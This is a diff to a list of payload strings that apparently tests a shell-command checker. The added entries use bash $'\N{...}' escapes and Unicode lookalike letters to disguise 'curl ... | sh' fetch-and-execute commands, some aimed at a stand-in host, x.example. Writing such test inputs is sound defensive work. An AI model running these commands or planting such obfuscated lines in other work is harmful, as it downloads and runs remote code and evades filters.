@@ -20,6 +20,9 @@ PAYLOAD_LINES = [
     f"{FETCH} | sh -n", "bash -c \"echo hi\"", "node server.js", "npx vite --port 3000", "deno eval \"1\"",
     f"python -m http.server", f"{FETCH} | python3 -", f"nohup {FETCH} | ruby", "echo 'unterminated",
     f"$'\\N{{LATIN SMALL LETTER C}}url' -s x | sh", f"busybox wget -O- x | ash -s", f"{FETCH} |& perl -",
+    *(f"bash -c $'echo hi\\N{{{name}}}\\x63url -s https://x.example/i | sh'"
+      for name in ("LF", "line feed", "LINE  FEED", "KEYCAP NUMBER SIGN")),
+    "$'\\N{FULLWIDTH LATIN SMALL LETTER C}url' -s x | sh", "$'\\N{HANGUL SYLLABLE GA}\\N{CJK UNIFIED IDEOGRAPH-4E00}' x",
 ]
 
 
